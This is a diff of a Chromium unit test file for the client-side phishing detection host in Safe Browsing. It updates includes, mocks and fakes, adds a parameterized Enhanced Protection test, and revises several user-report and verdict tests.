@@ -7,6 +7,8 @@
 #include <tuple>
 #include <utility>
 
+#include "base/base_switches.h"
+#include "base/containers/span.h"
 #include "base/files/file_path.h"
 #include "base/files/file_util.h"
 #include "base/functional/bind.h"
@@ -14,10 +16,11 @@
 #include "base/memory/raw_ptr.h"
 #include "base/memory/read_only_shared_memory_region.h"
 #include "base/memory/ref_counted.h"
+#include "base/memory/scoped_refptr.h"
 #include "base/metrics/statistics_recorder.h"
 #include "base/run_loop.h"
-#include "base/synchronization/waitable_event.h"
-#include "base/test/bind.h"
+#include "base/strings/string_number_conversions.h"
+#include "base/task/sequenced_task_runner.h"
 #include "base/test/gmock_callback_support.h"
 #include "base/test/gmock_move_support.h"
 #include "base/test/metrics/histogram_tester.h"
@@ -25,13 +28,13 @@
 #include "base/test/scoped_feature_list.h"
 #include "base/test/simple_test_tick_clock.h"
 #include "base/test/test_future.h"
+#include "base/types/expected.h"
+#include "build/build_config.h"
 #include "chrome/browser/history/history_service_factory.h"
 #include "chrome/browser/safe_browsing/chrome_client_side_detection_host_delegate.h"
-#include "chrome/browser/safe_browsing/chrome_safe_browsing_blocking_page_factory.h"
-#include "chrome/browser/safe_browsing/chrome_ui_manager_delegate.h"
-#include "chrome/browser/safe_browsing/safe_browsing_service.h"
+#include "chrome/browser/safe_browsing/interstitials/chrome_safe_browsing_blocking_page_factory.h"
+#include "chrome/browser/safe_browsing/interstitials/chrome_ui_manager_delegate.h"
 #include "chrome/browser/safe_browsing/verdict_cache_manager_factory.h"
-#include "chrome/common/chrome_switches.h"
 #include "chrome/common/url_constants.h"
 #include "chrome/test/base/chrome_render_view_host_test_harness.h"
 #include "chrome/test/base/testing_profile.h"
@@ -43,45 +46,53 @@
 #include "components/autofill/content/browser/test_content_autofill_driver.h"
 #include "components/autofill/core/browser/field_types.h"
 #include "components/autofill/core/browser/form_structure.h"
+#include "components/autofill/core/browser/foundations/autofill_manager_test_api.h"
 #include "components/autofill/core/browser/foundations/test_autofill_client.h"
 #include "components/autofill/core/browser/foundations/test_autofill_driver.h"
 #include "components/autofill/core/browser/foundations/test_browser_autofill_manager.h"
-#include "components/autofill/core/browser/test_utils/autofill_form_test_utils.h"
-#include "components/autofill/core/common/autofill_test_utils.h"
+#include "components/autofill/core/browser/test_utils/autofill_form_test_util.h"
+#include "components/autofill/core/common/autofill_test_util.h"
 #include "components/history/core/browser/history_database_params.h"
 #include "components/history/core/browser/history_service.h"
 #include "components/history/core/test/test_history_database.h"
 #include "components/permissions/test/mock_permission_prompt_factory.h"
 #include "components/permissions/test/mock_permission_request.h"
 #include "components/prefs/scoped_user_pref_update.h"
-#include "components/safe_browsing/content/browser/async_check_tracker.h"
 #include "components/safe_browsing/content/browser/client_side_detection_feature_cache.h"
 #include "components/safe_browsing/content/browser/client_side_detection_service.h"
-#include "components/safe_browsing/content/browser/client_side_phishing_model.h"
-#include "components/safe_browsing/content/browser/content_unsafe_resource_util.h"
-#include "components/safe_browsing/content/browser/credit_card_form_event.h"
-#include "components/safe_browsing/content/browser/ui_manager.h"
-#include "components/safe_browsing/content/browser/url_checker_holder.h"
+#include "components/safe_browsing/content/browser/interstitials/content_unsafe_resource_util.h"
+#include "components/safe_browsing/content/browser/interstitials/ui_manager.h"
+#include "components/safe_browsing/content/browser/url_checker/async_check_tracker.h"
+#include "components/safe_browsing/content/browser/url_checker/url_checker_holder.h"
 #include "components/safe_browsing/content/common/safe_browsing.mojom-shared.h"
+#include "components/safe_browsing/core/browser/client_side_detection/csd_model_type.h"
+#include "components/safe_browsing/core/browser/credit_card_form_event.h"
 #include "components/safe_browsing/core/browser/db/database_manager.h"
+#include "components/safe_browsing/core/browser/db/sb_protocol_manager_util.h"
 #include "components/safe_browsing/core/browser/db/test_database_manager.h"
-#include "components/safe_browsing/core/browser/db/v4_protocol_manager_util.h"
 #include "components/safe_browsing/core/browser/intelligent_scan_delegate.h"
+#include "components/safe_browsing/core/browser/safe_browsing_token_fetcher.h"
 #include "components/safe_browsing/core/browser/sync/sync_utils.h"
 #include "components/safe_browsing/core/browser/verdict_cache_manager.h"
+#include "components/safe_browsing/core/common/client_side_detection_enums.h"
 #include "components/safe_browsing/core/common/features.h"
 #include "components/safe_browsing/core/common/proto/csd.pb.h"
 #include "components/safe_browsing/core/common/safe_browsing_prefs.h"
 #include "components/safe_browsing/core/common/threat_enums.h"
 #include "components/security_interstitials/core/unsafe_resource.h"
+#include "components/sessions/core/session_id.h"
 #include "components/signin/public/identity_manager/identity_test_environment.h"
-#include "content/public/browser/back_forward_cache.h"
+#include "components/site_engagement/content/site_engagement_service.h"
+#include "components/viz/common/frame_sinks/copy_output_result.h"
 #include "content/public/browser/browser_task_traits.h"
 #include "content/public/browser/browser_thread.h"
+#include "content/public/browser/navigation_controller.h"
 #include "content/public/browser/navigation_entry.h"
 #include "content/public/browser/navigation_handle.h"
 #include "content/public/browser/render_frame_host.h"
+#include "content/public/browser/render_widget_host_view.h"
 #include "content/public/browser/web_contents.h"
+#include "content/public/test/browser_task_environment.h"
 #include "content/public/test/browser_test_utils.h"
 #include "content/public/test/mock_render_process_host.h"
 #include "content/public/test/navigation_simulator.h"
@@ -95,10 +106,13 @@
 #include "testing/gmock/include/gmock/gmock.h"
 #include "testing/gtest/include/gtest/gtest.h"
 #include "third_party/blink/public/common/associated_interfaces/associated_interface_provider.h"
+#include "third_party/skia/include/core/SkBitmap.h"
+#include "ui/base/page_transition_types.h"
+#include "ui/gfx/codec/png_codec.h"
 #include "url/gurl.h"
 
 #if BUILDFLAG(IS_ANDROID)
-#include "components/safe_browsing/core/browser/referring_app_info.h"
+#include "components/safe_browsing/core/browser/referring_app_info/referring_app_info.h"
 #endif
 
 using base::test::RunOnceClosure;
@@ -166,6 +180,11 @@ MATCHER_P(HasScamThreatSubtype, other, "") {
   return (other.threat_subtype == arg.threat_subtype);
 }
 
+MATCHER_P(HasThreatTypeAndSubtype, other, "") {
+  return (other.threat_type == arg.threat_type &&
+          other.threat_subtype == arg.threat_subtype);
+}
+
 MATCHER(EmptyLlamForcedTriggerInfoVerdict, "") {
   return !arg->has_llama_forced_trigger_info();
 }
@@ -197,14 +216,14 @@ class MockClientSideDetectionService : public ClientSideDetectionService {
                     ClientReportPhishingRequestCallback,
                     const std::string&));
   MOCK_CONST_METHOD1(IsPrivateIPAddress, bool(const net::IPAddress&));
-  MOCK_CONST_METHOD1(IsLocalResource, bool(const net::IPAddress&));
   MOCK_METHOD2(GetValidCachedResult, bool(const GURL&, bool*));
   MOCK_METHOD0(AtPhishingReportLimit, bool());
-  MOCK_METHOD0(GetModelSharedMemoryRegion, base::ReadOnlySharedMemoryRegion());
-  MOCK_METHOD0(GetModelType, CSDModelType());
-  MOCK_METHOD0(IsModelAvailable, bool());
-  MOCK_METHOD0(HasImageEmbeddingModel, bool());
-  MOCK_METHOD0(IsModelMetadataImageEmbeddingVersionMatching, bool());
+  MOCK_CONST_METHOD0(GetModelSharedMemoryRegion,
+                     base::ReadOnlySharedMemoryRegion());
+  MOCK_CONST_METHOD0(GetModelType, CSDModelType());
+  MOCK_CONST_METHOD0(IsModelAvailable, bool());
+  MOCK_CONST_METHOD0(HasImageEmbeddingModel, bool());
+  MOCK_CONST_METHOD0(IsModelMetadataImageEmbeddingVersionMatching, bool());
 };
 
 class MockSafeBrowsingUIManager : public SafeBrowsingUIManager {
@@ -213,7 +232,7 @@ class MockSafeBrowsingUIManager : public SafeBrowsingUIManager {
       : SafeBrowsingUIManager(
             std::make_unique<ChromeSafeBrowsingUIManagerDelegate>(),
             std::make_unique<ChromeSafeBrowsingBlockingPageFactory>(),
-            GURL(chrome::kChromeUINewTabURL)) {}
+            chrome::ChromeUINewTabURLAsGURL()) {}
 
   MockSafeBrowsingUIManager(const MockSafeBrowsingUIManager&) = delete;
   MockSafeBrowsingUIManager& operator=(const MockSafeBrowsingUIManager&) =
@@ -248,6 +267,7 @@ class MockSafeBrowsingDatabaseManager : public TestSafeBrowsingDatabaseManager {
       CheckUrlForHighConfidenceAllowlistCallback callback) override {
     std::string url = gurl.spec();
     DCHECK(urls_allowlist_match_.contains(url));
+    hc_check_count_++;
 
     ui_task_runner()->PostTask(
         FROM_HERE,
@@ -262,11 +282,14 @@ class MockSafeBrowsingDatabaseManager : public TestSafeBrowsingDatabaseManager {
     urls_allowlist_match_[url] = match;
   }
 
+  int hc_check_count() const { return hc_check_count_; }
+
  protected:
   ~MockSafeBrowsingDatabaseManager() override = default;
 
  private:
   base::flat_map<std::string, bool> urls_allowlist_match_;
+  int hc_check_count_ = 0;
 };
 
 class MockClientSideDetectionHostDelegate
@@ -313,7 +336,10 @@ class MockIntelligentScanDelegate : public IntelligentScanDelegate {
   MOCK_METHOD(ModelType, GetIntelligentScanModelType, (bool), (override));
   MOCK_METHOD(std::optional<base::UnguessableToken>,
               StartIntelligentScan,
-              (std::string, IntelligentScanDoneCallback),
+              (std::string,
+               std::string,
+               std::optional<std::string>,
+               IntelligentScanDoneCallback),
               (override));
   MOCK_METHOD(bool,
               CancelIntelligentScan,
@@ -348,7 +374,7 @@ class FakePhishingDetector : public mojom::PhishingDetector {
   FakePhishingDetector(const FakePhishingDetector&) = delete;
   FakePhishingDetector& operator=(const FakePhishingDetector&) = delete;
 
-  ~FakePhishingDetector() override = default;
+  ~FakePhishingDetector() override { Reset(); }
 
   void BindReceiver(mojo::ScopedInterfaceEndpointHandle handle) {
     receivers_.Add(this,
@@ -362,7 +388,13 @@ class FakePhishingDetector : public mojom::PhishingDetector {
       safe_browsing::mojom::ClientSideDetectionType request_type,
       StartPhishingDetectionCallback callback) override {
     url_ = url;
+    request_type_ = request_type;
     phishing_detection_started_ = true;
+    phishing_detection_start_count_++;
+    if (hold_phishing_detection_callback_) {
+      held_phishing_detection_callback_ = std::move(callback);
+      return;
+    }
 
     // The callback must be run before destruction, so send a minimal
     // ClientPhishingRequest.
@@ -384,18 +416,103 @@ class FakePhishingDetector : public mojom::PhishingDetector {
 
   void Reset() {
     phishing_detection_started_ = false;
+    phishing_detection_start_count_ = 0;
     url_ = GURL();
+    request_type_ = std::nullopt;
+    if (held_phishing_detection_callback_) {
+      std::move(held_phishing_detection_callback_)
+          .Run(mojom::PhishingDetectorResult::CANCELLED, std::nullopt);
+    }
   }
 
   bool phishing_detection_started() const {
     return phishing_detection_started_;
   }
 
+  std::optional<safe_browsing::mojom::ClientSideDetectionType>
+  last_request_type() const {
+    return request_type_;
+  }
+
+  int phishing_detection_start_count() const {
+    return phishing_detection_start_count_;
+  }
+
+  void set_hold_phishing_detection_callback(bool hold) {
+    hold_phishing_detection_callback_ = hold;
+  }
+
+  void RunHeldPhishingDetectionCallback() {
+    ClientPhishingRequest request;
+    request.set_client_score(0.8);
+    std::move(held_phishing_detection_callback_)
+        .Run(mojom::PhishingDetectorResult::SUCCESS,
+             mojo_base::ProtoWrapper(request));
+  }
+
  private:
   mojo::AssociatedReceiverSet<mojom::PhishingDetector> receivers_;
   bool phishing_detection_started_ = false;
+  int phishing_detection_start_count_ = 0;
   GURL url_;
+  std::optional<safe_browsing::mojom::ClientSideDetectionType> request_type_;
+  bool hold_phishing_detection_callback_ = false;
+  StartPhishingDetectionCallback held_phishing_detection_callback_;
 };
+
+namespace {
+
+SkBitmap CreateTestBitmap() {
+  SkBitmap bitmap;
+  bitmap.allocN32Pixels(48, 48);
+  bitmap.eraseColor(SK_ColorWHITE);
+  return bitmap;
+}
+
+// Fakes `RenderWidgetHostView::CopyFromSurface` for viewport screenshot
+// capture; the test view has no compositing surface.
+class FakeVisualCapturer : public ClientSideDetectionHost::VisualCapturer {
+ public:
+  FakeVisualCapturer()
+      : next_result_(viz::CopyOutputBitmapWithMetadata(CreateTestBitmap())) {}
+  FakeVisualCapturer(const FakeVisualCapturer&) = delete;
+  FakeVisualCapturer& operator=(const FakeVisualCapturer&) = delete;
+  ~FakeVisualCapturer() override = default;
+
+  void CopyFromSurface(content::WebContents* web_contents,
+                       base::TimeDelta timeout,
+                       CopyCallback callback) override {
+    ++copy_count_;
+    last_timeout_ = timeout;
+    if (defer_copy_) {
+      pending_copy_callback_ = std::move(callback);
+      return;
+    }
+    base::SequencedTaskRunner::GetCurrentDefault()->PostTask(
+        FROM_HERE, base::BindOnce(std::move(callback), next_result_));
+  }
+
+  void FinishDeferredCopy() {
+    ASSERT_TRUE(pending_copy_callback_);
+    std::move(pending_copy_callback_).Run(next_result_);
+  }
+
+  void set_next_result(content::CopyFromSurfaceResult result) {
+    next_result_ = std::move(result);
+  }
+  void set_defer_copy(bool defer) { defer_copy_ = defer; }
+  int copy_count() const { return copy_count_; }
+  base::TimeDelta last_timeout() const { return last_timeout_; }
+
+ private:
+  content::CopyFromSurfaceResult next_result_;
+  bool defer_copy_ = false;
+  CopyCallback pending_copy_callback_;
+  int copy_count_ = 0;
+  base::TimeDelta last_timeout_;
+};
+
+}  // namespace
 
 class ClientSideDetectionHostTestBase : public ChromeRenderViewHostTestHarness {
  public:
@@ -417,10 +534,15 @@ class ClientSideDetectionHostTestBase : public ChromeRenderViewHostTestHarness {
     raw_ptr<ClientSideDetectionHostTestBase> harness_;
   };
 
-  explicit ClientSideDetectionHostTestBase(bool is_incognito)
-      : is_incognito_(is_incognito) {}
+  template <typename... TaskEnvironmentTraits>
+  explicit ClientSideDetectionHostTestBase(bool is_incognito,
+                                           TaskEnvironmentTraits&&... traits)
+      : ChromeRenderViewHostTestHarness(
+            content::BrowserTaskEnvironment::REAL_IO_THREAD,
+            std::forward<TaskEnvironmentTraits>(traits)...),
+        is_incognito_(is_incognito) {}
 
-  void InitTestApi(content::RenderFrameHost* rfh) {
+  virtual void InitTestApi(content::RenderFrameHost* rfh) {
     rfh->GetRemoteAssociatedInterfaces()->OverrideBinderForTesting(
         mojom::PhishingDetector::Name_,
         base::BindRepeating(&FakePhishingDetector::BindReceiver,
@@ -428,6 +550,12 @@ class ClientSideDetectionHostTestBase : public ChromeRenderViewHostTestHarness {
   }
 
   void SetUp() override {
+    if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
+      // Note that on builds that use DBus, TearDown after GTEST_SKIP may crash
+      // in a way that does not register as a build failure. See b/490133826 and
+      // b/462607324 tracking the root cause.
+      GTEST_SKIP();
+    }
     ChromeRenderViewHostTestHarness::SetUp();
 
     observer_ = std::make_unique<WebContentsObserver>(this, web_contents());
@@ -447,7 +575,8 @@ class ClientSideDetectionHostTestBase : public ChromeRenderViewHostTestHarness {
 
     // Inject service classes.
     csd_service_ = std::make_unique<NiceMock<MockClientSideDetectionService>>();
-    database_manager_ = new NiceMock<MockSafeBrowsingDatabaseManager>();
+    database_manager_ =
+        base::MakeRefCounted<NiceMock<MockSafeBrowsingDatabaseManager>>();
     ui_manager_ = new NiceMock<MockSafeBrowsingUIManager>();
 
     identity_test_env_.MakePrimaryAccountAvailable(
@@ -455,7 +584,8 @@ class ClientSideDetectionHostTestBase : public ChromeRenderViewHostTestHarness {
 
     csd_host_ =
         ChromeClientSideDetectionHostDelegate::CreateHost(web_contents());
-    csd_host_->set_client_side_detection_service(csd_service_->GetWeakPtr());
+    csd_host_->set_client_side_detection_service_for_testing(
+        csd_service_->GetWeakPtr());
     csd_host_->set_ui_manager(ui_manager_.get());
     csd_host_->set_database_manager(database_manager_.get());
     csd_host_->set_tick_clock_for_testing(&clock_);
@@ -480,9 +610,13 @@ class ClientSideDetectionHostTestBase : public ChromeRenderViewHostTestHarness {
     NavigateAndCommit(GURL("about:blank"));
 
     testing::DefaultValue<CSDModelType>::Set(CSDModelType::kFlatbuffer);
+    setup_called_ = true;
   }
 
   void TearDown() override {
+    if (!setup_called_) {
+      return;
+    }
     raw_token_fetcher_ = nullptr;
     raw_delegate_ = nullptr;
 
@@ -501,8 +635,8 @@ class ClientSideDetectionHostTestBase : public ChromeRenderViewHostTestHarness {
     csd_host_->PhishingDetectionDone(
         csd_type,
         /*is_sample_ping=*/false, /*did_match_high_confidence_allowlist=*/false,
-        clock_.NowTicks(), mojom::PhishingDetectorResult::SUCCESS,
-        std::move(verdict));
+        /*is_invalid_ip=*/false, clock_.NowTicks(),
+        mojom::PhishingDetectorResult::SUCCESS, std::move(verdict));
   }
 
   void PhishingDetectionDoneWithHighConfidenceAllowlistMatch(
@@ -510,24 +644,37 @@ class ClientSideDetectionHostTestBase : public ChromeRenderViewHostTestHarness {
     csd_host_->PhishingDetectionDone(
         ClientSideDetectionType::TRIGGER_MODELS,
         /*is_sample_ping=*/false, /*did_match_high_confidence_allowlist=*/true,
-        clock_.NowTicks(), mojom::PhishingDetectorResult::SUCCESS,
-        std::move(verdict));
+        /*is_invalid_ip=*/false, clock_.NowTicks(),
+        mojom::PhishingDetectorResult::SUCCESS, std::move(verdict));
   }
 
   void PhishingDetectionError(mojom::PhishingDetectorResult error) {
     csd_host_->PhishingDetectionDone(
         ClientSideDetectionType::TRIGGER_MODELS,
         /*is_sample_ping=*/false, /*did_match_high_confidence_allowlist=*/false,
-        clock_.NowTicks(), error, std::nullopt);
+        /*is_invalid_ip=*/false, clock_.NowTicks(), error, std::nullopt);
   }
 
+  // Sets up mock expectations on `csd_service_` and `database_manager_` for
+  // pre-classification checks on `url`, and initializes
+  // `pre_classification_run_loop_` to observe the check result histogram.
+  //
+  // Parameters:
+  //   - `url`: The URL undergoing pre-classification checks.
+  //   - `is_private`: If non-null, sets expectation on `IsPrivateIPAddress`.
+  //   - `match_csd_allowlist`: If non-null, sets expectation on
+  //     `CheckCsdAllowlistUrl` and `CanCheckUrl` for `url`. If null, expects
+  //     `CheckCsdAllowlistUrl` to not be called.
+  //   - `get_valid_cached_result`: If non-null, sets expectation on
+  //     `GetValidCachedResult`.
+  //   - `over_phishing_report_limit`: If non-null, sets expectation on
+  //     `AtPhishingReportLimit`.
   void ExpectPreClassificationChecks(
       const GURL& url,
       const bool* is_private = nullptr,
       const bool* match_csd_allowlist = nullptr,
       const bool* get_valid_cached_result = nullptr,
-      const bool* over_phishing_report_limit = nullptr,
-      const bool* is_local = nullptr) {
+      const bool* over_phishing_report_limit = nullptr) {
     if (is_private) {
       EXPECT_CALL(*csd_service_, IsPrivateIPAddress(_))
           .WillOnce(Return(*is_private));
@@ -536,7 +683,7 @@ class ClientSideDetectionHostTestBase : public ChromeRenderViewHostTestHarness {
       EXPECT_CALL(*database_manager_.get(), CheckCsdAllowlistUrl(url, _))
           .WillOnce(Return(*match_csd_allowlist ? AsyncMatch::MATCH
                                                 : AsyncMatch::NO_MATCH));
-      EXPECT_CALL(*database_manager_.get(), CanCheckUrl(_))
+      EXPECT_CALL(*database_manager_.get(), CanCheckUrl(url))
           .WillOnce(Return(true));
     } else {
       EXPECT_CALL(*database_manager_.get(), CheckCsdAllowlistUrl(url, _))
@@ -551,10 +698,6 @@ class ClientSideDetectionHostTestBase : public ChromeRenderViewHostTestHarness {
       EXPECT_CALL(*csd_service_, AtPhishingReportLimit())
           .WillOnce(Return(*over_phishing_report_limit));
     }
-    if (is_local) {
-      EXPECT_CALL(*csd_service_, IsLocalResource(_))
-          .WillOnce(Return(*is_local));
-    }
 
     pre_classification_run_loop_ = std::make_unique<base::RunLoop>();
     pre_classification_histogram_observer_ = std::make_unique<
@@ -565,22 +708,31 @@ class ClientSideDetectionHostTestBase : public ChromeRenderViewHostTestHarness {
             pre_classification_run_loop_->QuitClosure()));
   }
 
-  // Wait for the preclassification check histogram to be logged, then
-  // flush the generated IPC (if it exists).
+  // Flushes any pending mojo calls on `csd_host_->phishing_detector_` if
+  // bound, ensuring that IPC messages to `fake_phishing_detector_` are
+  // dispatched.
+  void FlushPhishingDetectorForTesting() {
+    if (csd_host_->phishing_detector_) {
+      csd_host_->phishing_detector_.FlushForTesting();
+    }
+  }
+
+  // Waits for the preclassification check histogram to be logged using
+  // `pre_classification_run_loop_`, then flushes the generated IPC (if it
+  // exists) by calling `FlushPhishingDetectorForTesting()`.
   void WaitAndCheckPreClassificationChecks() {
     if (!pre_classification_run_loop_->AnyQuitCalled()) {
       pre_classification_run_loop_->Run();
     }
-    if (csd_host_->phishing_detector_) {
-      csd_host_->phishing_detector_.FlushForTesting();
-    }
+    FlushPhishingDetectorForTesting();
   }
 
   void NotifyClientSideDetectionObservers() {
     content::WebContentsTester::For(web_contents())
         ->TestDidFirstVisuallyNonEmptyPaint();
     if (csd_host_) {
-      csd_host_->OnFirstContentfulPaintInPrimaryMainFrame();
+      csd_host_->OnFirstContentfulPaintInPrimaryMainFrame(
+          base::TimeTicks::Now());
     }
   }
 
@@ -594,7 +746,8 @@ class ClientSideDetectionHostTestBase : public ChromeRenderViewHostTestHarness {
         NotifyClientSideDetectionObservers();
       } else {
         if (csd_host_) {
-          csd_host_->OnFirstContentfulPaintInPrimaryMainFrame();
+          csd_host_->OnFirstContentfulPaintInPrimaryMainFrame(
+              base::TimeTicks::Now());
         }
         content::WebContentsTester::For(web_contents())
             ->TestDidFirstVisuallyNonEmptyPaint();
@@ -661,10 +814,30 @@ class ClientSideDetectionHostTestBase : public ChromeRenderViewHostTestHarness {
         return "ImageEmbeddingMatch";
       case safe_browsing::ClientSideDetectionType::USER_REPORT:
         return "UserReport";
+      case safe_browsing::ClientSideDetectionType::UNFAMILIAR_LOGIN_PAGE:
+        return "UnfamiliarLoginPage";
+      case safe_browsing::ClientSideDetectionType::POLICY_ENGINE:
+        return "PolicyEngine";
     }
   }
 
  protected:
+  void SetHighConfidenceAllowlistAcceptanceRate(float acceptance_rate) {
+    csd_host_->set_high_confidence_allowlist_acceptance_rate_for_testing(
+        acceptance_rate);
+  }
+
+  void OnCreditCardFormVisitCountForTesting(
+      std::optional<base::TimeTicks> start_time,
+      credit_card_form::FieldDetectionHeuristic field_heuristic,
+      std::string event_name,
+      bool should_trigger,
+      history::DailyVisitsResult history_result) {
+    csd_host_->OnCreditCardFormVisitCount(start_time, field_heuristic,
+                                          event_name, should_trigger,
+                                          history_result);
+  }
+
   std::unique_ptr<ClientSideDetectionHost> csd_host_;
   std::unique_ptr<NiceMock<MockClientSideDetectionService>> csd_service_;
   scoped_refptr<NiceMock<MockSafeBrowsingUIManager>> ui_manager_;
@@ -684,12 +857,16 @@ class ClientSideDetectionHostTestBase : public ChromeRenderViewHostTestHarness {
   std::unique_ptr<base::RunLoop> pre_classification_run_loop_;
   std::unique_ptr<base::StatisticsRecorder::ScopedHistogramSampleObserver>
       pre_classification_histogram_observer_;
+  bool setup_called_ = false;
 };
 
 class ClientSideDetectionHostTest : public ClientSideDetectionHostTestBase {
  public:
-  ClientSideDetectionHostTest()
-      : ClientSideDetectionHostTestBase(false /*is_incognito*/) {}
+  template <typename... TaskEnvironmentTraits>
+  explicit ClientSideDetectionHostTest(TaskEnvironmentTraits&&... traits)
+      : ClientSideDetectionHostTestBase(
+            false /*is_incognito*/,
+            std::forward<TaskEnvironmentTraits>(traits)...) {}
 };
 
 class ClientSideDetectionHostIncognitoTest
@@ -699,11 +876,102 @@ class ClientSideDetectionHostIncognitoTest
       : ClientSideDetectionHostTestBase(true /*is_incognito*/) {}
 };
 
-TEST_F(ClientSideDetectionHostTest, PhishingDetectionDoneInvalidVerdict) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
+struct ClientSideDetectionHostOnlyESBTestParams {
+  bool is_esb_enabled;
+  bool is_feature_enabled;
+  bool is_new_observers_enabled;
+};
 
+class ClientSideDetectionHostOnlyESBTest
+    : public ClientSideDetectionHostTestBase,
+      public testing::WithParamInterface<
+          ClientSideDetectionHostOnlyESBTestParams> {
+ public:
+  ClientSideDetectionHostOnlyESBTest()
+      : ClientSideDetectionHostTestBase(false /*is_incognito*/) {}
+
+  void SetUp() override {
+    ClientSideDetectionHostTestBase::SetUp();
+    SetEnhancedProtectionPrefForTests(profile()->GetPrefs(),
+                                      GetParam().is_esb_enabled);
+    std::vector<base::test::FeatureRef> enabled_features;
+    std::vector<base::test::FeatureRef> disabled_features;
+
+    if (GetParam().is_feature_enabled) {
+      enabled_features.push_back(kClientSideDetectionOnlyESBClassification);
+    } else {
+      disabled_features.push_back(kClientSideDetectionOnlyESBClassification);
+    }
+
+    if (GetParam().is_new_observers_enabled) {
+      enabled_features.push_back(kClientSideDetectionNewObservers);
+    } else {
+      disabled_features.push_back(kClientSideDetectionNewObservers);
+    }
+
+    feature_list_.InitWithFeatures(enabled_features, disabled_features);
+  }
+};
+
+TEST_P(ClientSideDetectionHostOnlyESBTest,
+       TestPreClassificationCheckOnlyESBClassification) {
+  GURL url("http://host.com/");
+  database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
+
+  if (GetParam().is_feature_enabled && !GetParam().is_esb_enabled) {
+    // Should NOT trigger any classification.
+    EXPECT_CALL(*csd_service_, IsPrivateIPAddress(_)).Times(0);
+    EXPECT_CALL(*database_manager_.get(), CheckCsdAllowlistUrl(url, _))
+        .Times(0);
+    NavigateAndCommit(url);
+    base::RunLoop().RunUntilIdle();
+    fake_phishing_detector_.CheckMessage(nullptr);
+  } else if (GetParam().is_feature_enabled && GetParam().is_esb_enabled) {
+    // Should trigger classification.
+    ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse);
+    NavigateAndCommit(url);
+    WaitAndCheckPreClassificationChecks();
+    fake_phishing_detector_.CheckMessage(&url);
+  }
+}
+
+INSTANTIATE_TEST_SUITE_P(
+    All,
+    ClientSideDetectionHostOnlyESBTest,
+    testing::Values(ClientSideDetectionHostOnlyESBTestParams{
+                        /*is_esb_enabled=*/false,
+                        /*is_feature_enabled=*/false,
+                        /*is_new_observers_enabled=*/false},
+                    ClientSideDetectionHostOnlyESBTestParams{
+                        /*is_esb_enabled=*/false,
+                        /*is_feature_enabled=*/false,
+                        /*is_new_observers_enabled=*/true},
+                    ClientSideDetectionHostOnlyESBTestParams{
+                        /*is_esb_enabled=*/false,
+                        /*is_feature_enabled=*/true,
+                        /*is_new_observers_enabled=*/false},
+                    ClientSideDetectionHostOnlyESBTestParams{
+                        /*is_esb_enabled=*/false,
+                        /*is_feature_enabled=*/true,
+                        /*is_new_observers_enabled=*/true},
+                    ClientSideDetectionHostOnlyESBTestParams{
+                        /*is_esb_enabled=*/true,
+                        /*is_feature_enabled=*/false,
+                        /*is_new_observers_enabled=*/false},
+                    ClientSideDetectionHostOnlyESBTestParams{
+                        /*is_esb_enabled=*/true,
+                        /*is_feature_enabled=*/false,
+                        /*is_new_observers_enabled=*/true},
+                    ClientSideDetectionHostOnlyESBTestParams{
+                        /*is_esb_enabled=*/true,
+                        /*is_feature_enabled=*/true,
+                        /*is_new_observers_enabled=*/false},
+                    ClientSideDetectionHostOnlyESBTestParams{
+                        /*is_esb_enabled=*/true,
+                        /*is_feature_enabled=*/true,
+                        /*is_new_observers_enabled=*/true}));
+
+TEST_F(ClientSideDetectionHostTest, PhishingDetectionDoneInvalidVerdict) {
   // Case 0: renderer sends an invalid protobuf that we're unable to
   // parse. This has the same behavior as providing nullopt.
   EXPECT_CALL(*csd_service_, SendClientReportPhishingRequest(_, _, _)).Times(0);
@@ -712,10 +980,6 @@ TEST_F(ClientSideDetectionHostTest, PhishingDetectionDoneInvalidVerdict) {
 }
 
 TEST_F(ClientSideDetectionHostTest, PhishingDetectionDoneNotPhishing) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   // Case 1: client thinks the page is phishing.  The server does not agree.
   // No interstitial is shown.
   ClientSideDetectionService::ClientReportPhishingRequestCallback cb;
@@ -738,10 +1002,6 @@ TEST_F(ClientSideDetectionHostTest, PhishingDetectionDoneNotPhishing) {
 }
 
 TEST_F(ClientSideDetectionHostTest, PhishingDetectionDoneShowInterstitial) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   base::HistogramTester histogram_tester;
 
   // Case 2: client thinks the page is phishing and so does the server.
@@ -782,20 +1042,17 @@ TEST_F(ClientSideDetectionHostTest, PhishingDetectionDoneShowInterstitial) {
   histogram_tester.ExpectUniqueSample(
       "SBClientPhishing.HighConfidenceAllowlistMatchOnServerVerdictPhishy",
       false, 1);
+  histogram_tester.ExpectTotalCount("SBClientPhishing.Viewport.PixelsPerInch",
+                                    1);
 }
 
 TEST_F(ClientSideDetectionHostTest, UserReportSkipsAllowlist) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   GURL url("http://allowlisted.com/");
 
   // Set the URL as allowlisted.
   database_manager_->SetAllowlistLookupDetailsForUrl(url, true);
 
   // Common expectations for any classification.
-  EXPECT_CALL(*csd_service_, IsLocalResource(_)).WillRepeatedly(Return(false));
   EXPECT_CALL(*csd_service_, IsPrivateIPAddress(_))
       .WillRepeatedly(Return(false));
   EXPECT_CALL(*csd_service_, AtPhishingReportLimit())
@@ -817,18 +1074,17 @@ TEST_F(ClientSideDetectionHostTest, UserReportSkipsAllowlist) {
 
   // Now trigger USER_REPORT. It should skip allowlist and start classification.
   // CheckCsdAllowlistUrl should NOT be called again.
-  csd_host_->ReportUnsafeSite(SkBitmap());
+  base::test::TestFuture<void> future;
+  csd_host_->ReportUnsafeSite(SkBitmap(), future.GetCallback());
 
   base::RunLoop().RunUntilIdle();
+
+  EXPECT_TRUE(future.IsReady());
 
   fake_phishing_detector_.CheckMessage(&url);
 }
 
 TEST_F(ClientSideDetectionHostTest, UserReportSkipsReportLimit) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   GURL url("http://example.com/");
 
   // Set that we are at the phishing report limit.
@@ -836,7 +1092,6 @@ TEST_F(ClientSideDetectionHostTest, UserReportSkipsReportLimit) {
